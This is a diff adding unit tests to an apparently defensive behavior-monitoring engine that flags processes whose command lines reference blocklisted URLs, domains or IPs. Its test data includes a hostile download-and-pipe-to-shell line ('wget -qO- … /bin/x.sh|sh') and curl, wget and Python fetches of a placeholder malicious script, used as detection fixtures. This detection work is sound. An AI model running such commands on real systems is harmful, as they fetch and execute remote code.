@@ -15,6 +15,7 @@ from aegis.models import (
     SCORE_INTEL_NETWORK,
     BehaviorEvent,
     BehaviorKind,
+    Detection,
     DetectionLayer,
     Indicator,
     IndicatorKind,
@@ -509,6 +510,128 @@ def test_blocklisted_connection_matches_domains_by_host(config):
     assert db.calls[0]["host"] == "evil.example"
 
 
+@pytest.fixture()
+def listed_places():
+    from aegis.core.signatures import SignatureDB
+
+    with SignatureDB(None) as db:
+        for kind, value in (
+            ("url", "http://zly.example.net/bin/x.sh"), ("domain", "zla-domena.example"),
+            ("ipv4", "93.184.216.34"),
+        ):
+            db.add(Indicator(kind=IndicatorKind(kind), value=value, name="URLhaus.Zly", source="u"))
+        yield db
+
+
+def started(command: str, exe: str = "/usr/bin/curl", *, pid: int = 77) -> BehaviorEvent:
+    return BehaviorEvent(
+        kind=BehaviorKind.PROCESS_START, timestamp=9_350.0, pid=pid, path=exe,
+        process=exe.rsplit("/", 1)[-1], cmdline=command, extra={"exe": exe},
+    )
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "curl -s http://zly.example.net/bin/x.sh", "sh -c wget -qO- HTTP://Zly.Example.net:80/bin/x.sh|sh",
+        "wget https://cdn.zla-domena.example/inny/plik", "python3 -c urlopen('http://93.184.216.34:8080/a')",
+    ],
+)
+def test_a_command_with_a_listed_address_counts_like_a_connection(config, bus, listed_places, command):
+    """Connections are only seen by number, so what a list says about names and pages
+    never matched anything."""
+    engine = BehaviorEngine(config, bus, listed_places)
+    fired = engine.observe(started(command))
+    assert [d.rule for d in fired] == [BLOCKLIST]
+    assert fired[0].layer is DetectionLayer.INTEL and fired[0].threat_name == "URLhaus.Zly"
+    assert "://" in fired[0].detail and fired[0].score == SCORE_INTEL_NETWORK
+    # Worth telling, but nothing to stop a program for.
+    assert engine.verdict_for(77).severity is Severity.MEDIUM
+    assert "z listy zagrożeń" in bus.history(types={EventType.BEHAVIOR_ALERT})[-1].message
+
+
+@pytest.mark.parametrize(
+    "command, exe",
+    [
+        ("gedit /home/u/lista-adresow.txt", "/usr/bin/gedit"), ("firefox https://example.com/", "/usr/lib/firefox/firefox"),
+        ("grep -r http://zly.example.net/bin/x.sh /var/log", "/usr/bin/grep"),
+        ("vim +/http://zly.example.net/bin/x.sh lista.txt", "/usr/bin/vim"),
+        ("curl http://zly.example.net/", "/usr/bin/curl"), ("curl https://example.com/zla-domena.example", "/usr/bin/curl"),
+        ("ping zla-domena.example", "/usr/bin/ping"),
+    ],
+)
+def test_commands_that_only_look_or_mean_something_else(config, listed_places, command, exe):
+    engine = BehaviorEngine(config, None, listed_places)
+    assert engine.observe(started(command, exe)) == []
+
+
+def test_calling_oneself_grep_is_no_excuse(config, listed_places):
+    engine = BehaviorEngine(config, None, listed_places)
+    fired = engine.observe(started("grep http://zly.example.net/bin/x.sh", "/tmp/.x/grep"))
+    assert BLOCKLIST in {d.rule for d in fired}
+
+
+@pytest.mark.parametrize("connected_first", [False, True])
+def test_an_address_in_a_command_and_the_connection_to_it_are_one_finding(
+    config, listed_places, connected_first
+):
+    """Somebody clicked on a bad link.  Counted twice, that would suspend the browser.
+    Whether the name and the number belong together is unknown to us, and connections
+    are looked at more often than the list of processes."""
+    events = [
+        started("firefox http://zly.example.net/bin/x.sh http://zla-domena.example/", "/usr/lib/firefox/firefox"),
+        BehaviorEvent(kind=BehaviorKind.NET_CONNECT, timestamp=9_351.0, pid=77,
+                      remote_host="93.184.216.34", remote_port=8080),
+    ]
+    engine = BehaviorEngine(config, None, listed_places)
+    for event in reversed(events) if connected_first else events:
+        event.timestamp = 9_350.0
+        engine.observe(event)
+    verdict = engine.verdict_for(77)
+    assert [(d.rule, d.indicator.value) for d in verdict.detections] == [(BLOCKLIST, "93.184.216.34")]
+    assert verdict.severity is Severity.MEDIUM
+
+
+def test_one_bad_page_says_less_about_the_rest_of_the_site(config, listed_places):
+    """Enough for a warning, but not to stop "git", in which the scanner always finds
+    some little thing."""
+    from aegis.engine.verdict import fuse
+
+    listed_places.add(Indicator(kind=IndicatorKind.DOMAIN, value="szkola.example", name="URLhaus.X",
+                                source="u", tags=("malware-url", "derived-from-url")))
+    little = Detection(layer=DetectionLayer.HEURISTIC, rule="suspicious_api_strings",
+                       threat_name="Heur.X", score=12.0, confidence=0.5)
+
+    def judged(command: str) -> list[Detection]:
+        engine = BehaviorEngine(config, None, listed_places)
+        engine.observe(started(command, "/usr/bin/git"))
+        assert engine.verdict_for(77).severity is Severity.MEDIUM
+        return engine.verdict_for(77).detections
+
+    site = judged("git clone https://szkola.example/projekt.git")
+    page = judged("git clone http://zly.example.net/bin/x.sh")
+    assert fuse([*site, little])[1] is Severity.MEDIUM
+    assert fuse([*page, little])[1] is Severity.HIGH
+
+
+def test_two_listed_connections_still_weigh_more_than_one(config, listed_places):
+    listed_places.add(Indicator(kind=IndicatorKind.IPV4, value="93.184.216.35", name="C2", source="u"))
+    engine = BehaviorEngine(config, None, listed_places)
+    engine.observe(started("/home/u/bot http://zly.example.net/bin/x.sh", "/home/u/bot"))
+    for host in ("93.184.216.34", "93.184.216.35"):
+        engine.observe(BehaviorEvent(kind=BehaviorKind.NET_CONNECT, timestamp=9_351.0, pid=77,
+                                     remote_host=host, remote_port=443))
+    assert engine.verdict_for(77).severity is Severity.HIGH
+
+
+def test_file_changes_do_not_repeat_what_the_command_said(config, listed_places):
+    """They carry the command line of whoever made them."""
+    engine = BehaviorEngine(config, None, listed_places)
+    event = started("curl -O http://zly.example.net/bin/x.sh")
+    event.kind, event.path = BehaviorKind.FILE_CREATE, "/home/u/x.sh"
+    assert engine.observe(event) == []
+
+
 def test_failing_intel_lookup_does_not_break_monitoring(config):
     db = FakeSignatureDB()
     db.raise_on_lookup = True
@@ -517,6 +640,7 @@ def test_failing_intel_lookup_does_not_break_monitoring(config):
         BehaviorEvent(kind=BehaviorKind.NET_CONNECT, timestamp=9_400.0, pid=24,
                       remote_host="1.2.3.4", remote_port=53)
     ) == []
+    assert engine.observe(started("curl http://1.2.3.4/x")) == []
 
 
 def test_beacon_pattern_needs_regular_intervals(config):
